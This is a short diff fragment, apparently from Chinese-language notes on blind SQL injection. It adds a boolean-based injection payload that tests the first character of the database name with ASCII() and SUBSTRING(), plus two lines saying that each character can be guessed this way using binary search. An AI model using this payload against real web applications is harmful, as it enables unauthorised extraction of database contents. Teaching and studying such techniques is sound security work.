@@ -1,0 +1,3 @@
+1' AND ASCII(SUBSTRING(DATABASE(),1,1))>97#
+接下来我们可以使用ASCII()函数结合SUBSTRING()函数逐字符地对数据名中的各字符进行猜测破解
+这里可以使用二分法
